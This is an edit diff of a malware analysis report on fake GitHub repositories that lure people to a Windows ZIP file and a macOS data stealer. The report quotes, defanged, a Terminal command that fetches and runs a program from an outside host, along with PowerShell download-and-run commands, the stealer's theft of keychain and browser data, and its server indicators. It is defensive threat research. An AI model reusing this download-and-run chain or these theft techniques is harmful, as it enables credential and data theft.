@@ -42,7 +42,7 @@ On the second route, two of the repositories link to a `share.google` short link
 
 *The telegra\.ph page behind the short link\, captured 2026\-12\-07\. \(1\) Leads to the ZIP file on GitLab\. \(2\) Leads to the page with the macOS command*
 
-The Windows link gives a ZIP file of about 100 MB hosted on GitLab. The copy downloaded in an isolated virtual machine was not unpacked for this case, but its file list shows one Windows program, two text files and one other large file. A Windows installer from the same route was read later and is described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
+The Windows link gives a ZIP file of about 100 MB hosted on GitLab. I downloaded it in an isolated virtual machine and did not unpack it. Its file list shows one Windows program, two text files and one other large file. A Windows installer from the same route was read later and is described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
 
 The macOS link opens a second `telegra.ph` page, which tells people to open Terminal and paste this line, shortened here in the middle:
 
@@ -64,11 +64,11 @@ cd $TMPDIR && curl -O hxxps://toolset17[.]tools/qgiaes9ohm1xnpo2 && xattr -c qgi
 
 The line saves a program in the temporary folder, clears its extended attributes, where macOS keeps the mark for downloaded files, makes it executable and starts it.
 
-On the same day, one request that looked like a browser got a different and longer script, which was not checked a second time. Going by its code, that script stops before it would unpack anything, and my guess is that it is there for people who open the address to check it.
+On the same day, one request that looked like a browser got a different and longer script, which I did not check a second time. Going by its code, that script stops before it would unpack anything, and my guess is that it is there for people who open the address to check it.
 
 ## The payload
 
-The program that this line fetches, retrieved and read without running it, is a data stealer for macOS. Its decoded configuration holds four servers, and its code uses that list to send data out and to fetch more programs.
+The program that this line fetches is a data stealer for macOS, which I read without running it. Its decoded configuration holds four servers, and its code uses that list to send data out and to fetch more programs.
 
 The program shows a false System Settings box that asks for the password. It copies the keychain, where macOS keeps passwords, and collects browser data along with Notes and Telegram data, while a small AppleScript inside the program collects files from Desktop, Documents and Downloads.
 
@@ -78,7 +78,7 @@ The program shows a false System Settings box that asks for the password. It cop
 
 The script takes only files that lie directly in those three folders and have one of 11 file types, such as `docx`, `xlsx`, `pdf` and `kdbx`, and it stops at a total of 5 MB. The program then uploads what it collected.
 
-The program can also replace the Ledger wallet app and show a false error message, and it downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. Discord and a list of crypto wallets are named in the program too, but the code that would copy that data was not read.
+The program can also replace the Ledger wallet app and show a false error message, and it downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. It also names Discord and a list of crypto wallets, but I did not read the code that would copy that data.
 
 ## Infrastructure
 
@@ -141,21 +141,21 @@ page.ip:"51.161.177[.]225"
 
 On 2026-12-22 the searches showed both names on both addresses. `bot-protect[.]cc` was behind an anti-bot check, and a scan of 2026-12-21 shows it on `185.7.214[.]205`. Earlier, on 2026-12-12, public scans had both `bot-protect[.]cc` and `verify-node[.]cc` on `85.193.69[.]72`. Unrelated names use these last two addresses too, so an address alone is a weak match.
 
-On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` and `willow[.]limerence[.]at`, which hosts in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used. Hosts of both cases also answered from `185.7.214[.]205` and `85.193.69[.]72`, which unrelated names use too, so the name servers may belong to a shared protection service. Their owner is not recorded.
+On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` and `willow[.]limerence[.]at`, which hosts in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used. Hosts of both cases also answered from `185.7.214[.]205` and `85.193.69[.]72`, which unrelated names use too, so the name servers may belong to a shared protection service.
 
-A public scan of 2026-12-28 shows almost the same page on `node-approve[.]cc` as on `verify-node[.]cc` three days earlier, with 320 of 322 long lines alike. The pages of `security-guard[.]cc` and `check-now[.]cc`, loaded in an isolated machine, use the same captcha service as other hosts of this case. `bot-clean[.]cc` answered too, but its page was not compared.
+A public scan of 2026-12-28 shows almost the same page on `node-approve[.]cc` as on `verify-node[.]cc` three days earlier, with 320 of 322 long lines alike. I loaded the pages of `security-guard[.]cc` and `check-now[.]cc` in an isolated machine, and they use the same captcha service as other hosts of this case. `bot-clean[.]cc` answered too, but I did not compare its page.
 
-A load of `verify-js[.]cc` in an isolated machine on 2026-12-26 answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Three public scans of 2026-12-25 show the page of `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and later that day the name no longer resolved. Unrelated names answer from this address too, so the address alone is a weak match.
+When I loaded `verify-js[.]cc` in an isolated machine on 2026-12-26, it answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Three public scans of 2026-12-25 show the page of `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and later that day the name no longer resolved. Unrelated names answer from this address too, so the address alone is a weak match.
 
 ### The command
 
 A public scan of 2026-12-19 recorded what `verify-node[.]cc` hands out. The page asked `api[.]verify-node[.]cc` and got two commands back, one for PowerShell and one for the Windows command prompt that starts PowerShell. Both download a script from `tunnelfiles[.]sbs/update/v3` and run it in memory.
 
-`tunnelfiles[.]sbs` was registered on 2026-12-17 and is a script host of the case [fake-github-install-pages](../fake-github-install-pages/), so on that day the check page of this case handed people on to a host of that one. The script it served then was not recorded. Of five public scans of the address, from 2026-12-17 to 2026-12-21, three got the short decoy page that a second visitor gets and two got no answer.
+`tunnelfiles[.]sbs` was registered on 2026-12-17 and is a script host of the case [fake-github-install-pages](../fake-github-install-pages/), so on that day the check page of this case handed people on to a host of that one. I have no copy of the script it served then. Of five public scans of the address, from 2026-12-17 to 2026-12-21, three got the short decoy page that a second visitor gets and two got no answer.
 
 The two gateway hosts from November also led to script hosts of [fake-github-install-pages](../fake-github-install-pages/). In a scan of 2026-11-17 the page on `activation-gateway[.]cc` showed a command that names `cdn[.]gateway-activation[.]cc`. By 2026-12-02 `activation-gateway[.]com` forwarded to `activation-full[.]cc`, where the command named `tunnel-release[.]sbs`, and on 2026-12-11 it named `tunnel-release[.]lol`.
 
-The public scans I read hold no command for `verify-unlock[.]cc`, `verify-security[.]cc`, `verify-js[.]cc`, `bot-protect[.]cc` or `cmd[.]bot-checker[.]cc`. The pages of the first three run nearly the same script as the one on `verify-node[.]cc`, each asking its own `api` address for the command. They may lead to the same script hosts, but a copied page would look the same. The other two use another template, and where they lead is not known. No command was seen for the four hosts of 28 and 29 December either.
+The public scans I read hold no command for `verify-unlock[.]cc`, `verify-security[.]cc`, `verify-js[.]cc`, `bot-protect[.]cc` or `cmd[.]bot-checker[.]cc`, and I saw none for the four hosts of 28 and 29 December. The pages of the first three run nearly the same script as the one on `verify-node[.]cc`, each asking its own `api` address for the command. They may lead to the same script hosts, but a copied page would look the same. The other two use another template, and I don't know where they lead.
 
 ### Accounts
 
@@ -165,11 +165,11 @@ The 4,257 December repositories belong to 4,237 accounts, so nearly every accoun
 
 *Accounts behind the December repositories by year of creation\, for the 1\,138 of 4\,237 with a recorded date\, added between 2026\-12\-24 and 2026\-12\-27*
 
-Old accounts would fit accounts taken from other people, but they can also be bought or kept for later, and the other accounts may look different. It is not known whether the accounts were made for this, and an owner may be a victim. At least 20 of the repositories are forks, whose owners may only have copied a lure. The count is not complete, because the search reached only part of the repositories without stars, and not every site was checked to be online.
+Old accounts would fit accounts taken from other people, but they can also be bought or kept for later, so an owner may be a victim. At least 20 of the repositories are forks, whose owners may only have copied a lure. The count is not complete, because the search reached only part of the repositories without stars, and I did not check every site.
 
 ### Stealer servers
 
-The four servers in the stealer's configuration are `lewokodwqko[.]icu`, `shopguoerve[.]pro`, `dfsjfisafosdikfos[.]info` and `isosissisisossfiof[.]com`. The first was registered on 2026-07-09 and the last on 2026-08-19. A public scan of the last one from 2026-11-26 shows a login page with the title "MioLab" and the Russian word for login, but whether that is the name of the stealer is not known.
+The four servers in the stealer's configuration are `lewokodwqko[.]icu`, `shopguoerve[.]pro`, `dfsjfisafosdikfos[.]info` and `isosissisisossfiof[.]com`. The first was registered on 2026-07-09 and the last on 2026-08-19. A public scan of the last one from 2026-11-26 shows a login page with the title "MioLab" and the Russian word for login, which may or may not be the name of the stealer.
 
 ![screenshot of a dark login page named miolab access with its page title below](images/5afd23ce3e9b.png)
 
@@ -181,15 +181,15 @@ The hash of that page makes a better pivot than the names, and this is the searc
 hash:325a997f6fb1ef2d97af7afbe11f5250240c8aa84bf77c4ccb8a73b832d30e39
 ```
 
-On 2026-12-22 its results included scans of all four stealer servers, and of `kweokdqlwpldpqldpqldq[.]com`, `owqkoqoqoqoqoqqoqoo[.]info`, `wdqoqwdkoqdw[.]info` and `196.251.107[.]171`, with the same main document byte for byte. These three domains and one address are in the indicator list with the role "host with the same page", and the match alone does not show that they delivered anything. Programs like this can be rented, so the servers do not show who runs the repositories.
+On 2026-12-22 its results included scans of all four stealer servers, and of `kweokdqlwpldpqldpqldq[.]com`, `owqkoqoqoqoqoqqoqoo[.]info`, `wdqoqwdkoqdw[.]info` and `196.251.107[.]171`, with the same main document byte for byte. These three domains and one address are in the indicator list with the role "host with the same page", because the page is all that ties them to the stealer. Programs like this can be rented, so the servers do not show who runs the repositories.
 
 ### Reach
 
-No figure was found for how many people downloaded the ZIP file or ran the macOS command. The closest one is the public view counter of the `telegra.ph` page for macOS, which stood at 7,211 views since May 2026 when it was read on 2026-12-07. Most of those views came before November 2026, and `toolset17[.]tools` was registered on 2026-11-01, so they probably predate the command shown above.
+I found no figure for how many people downloaded the ZIP file or ran the macOS command. The closest one is the public view counter of the `telegra.ph` page for macOS, which stood at 7,211 views since May 2026 when it was read on 2026-12-07. Most of those views came before November 2026, and `toolset17[.]tools` was registered on 2026-11-01, so they probably predate the command shown above.
 
 The counter shows page loads, and one person or a researcher can account for several of them. The view count of the `telegra.ph` page before it is given in [fake-desktop-app-share-links](../fake-desktop-app-share-links/), which shares the `share.google` link.
 
-On 2026-12-17, 13 of the 14 repositories recorded in November were online, with between 1 and 11 stars each, but a star does not show that anyone followed the link. GitHub shows page views only to people with write access to a repository.
+On 2026-12-17, 13 of the 14 repositories recorded in November were online, with between 1 and 11 stars each. GitHub shows page views only to people with write access to a repository.
 
 ## Recap
 
@@ -204,7 +204,7 @@ The hosts are easy to replace, so also look for the chain itself, from a README 
 
 ## Detection
 
-The first four rows come from the repositories, pages and ZIP file list recorded in isolated machines. The rest come from reading the code of the macOS program, which was never run.
+The first four rows come from the repositories, pages and ZIP file list recorded in isolated machines. The rest come from the code of the macOS program.
 
 | Behaviour | Where to look | What it looks like |
 |---|---|---|
@@ -229,7 +229,7 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 
 **If you ran the PowerShell command**
 
-- Take the computer off the network and follow the steps in [fake-github-install-pages](../fake-github-install-pages/). The script behind the command was not recorded, so there is no list of files to look for.
+- Take the computer off the network and follow the steps in [fake-github-install-pages](../fake-github-install-pages/). I have no copy of the script behind the command, so there is no list of files to look for.
 
 **If you downloaded the ZIP file**
 
@@ -243,11 +243,11 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 
 ## Unknowns
 
-Nothing was installed or run for this case, and the ZIP file was not unpacked. The macOS program was read without running it, so none of its behaviour was observed, and the code that would copy Discord or wallet data was not read. None of the four stealer servers was contacted.
+I installed and ran nothing for this case and contacted none of the four stealer servers. The behaviour of the macOS program comes from its code.
 
-For the December group I read the page files on GitHub and public scans of the check pages. A command was recorded only for `verify-node[.]cc`, and neither the script it fetches nor any malware file was seen, so what these nine hosts deliver in the end is not known. The pictures of the lure pages do not show where each page led.
+For the December group I read the page files on GitHub and public scans of the check pages. I have a command only for `verify-node[.]cc`, and neither the script it fetches nor any malware file, so what these nine hosts deliver in the end is open. The pictures of the lure pages do not show where each page led.
 
-This case is separate from [windows-defender-cc-lure-repos](../windows-defender-cc-lure-repos/) because the route to the download is different. It does not claim that one operator runs both these repositories and the README-command lures, and it is not attributed to anybody. The step from `verify-node[.]cc` to [fake-github-install-pages](../fake-github-install-pages/) was recorded on one day, and it does not show who runs either part.
+This case is separate from [windows-defender-cc-lure-repos](../windows-defender-cc-lure-repos/) because the route to the download is different. I don't know whether one operator runs both these repositories and the README-command lures, and I attribute the case to nobody. The step from `verify-node[.]cc` to [fake-github-install-pages](../fake-github-install-pages/) was recorded on one day, and it does not show who runs either part.
 
 ## Notes
 
